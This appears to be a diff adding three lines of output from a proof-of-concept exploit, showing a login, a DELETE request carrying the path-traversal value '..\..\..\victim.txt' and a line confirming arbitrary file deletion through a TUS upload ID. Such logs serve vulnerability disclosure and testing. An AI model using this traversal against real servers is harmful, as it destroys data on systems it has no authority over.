@@ -1,0 +1,3 @@
+[*] login status=302 location=/ -> OK
+[*] DELETE ..\..\..\victim.txt            -> 204 | victim exists: False
+[+] CONFIRMED: arbitrary file deleted via TUS uploadId traversal
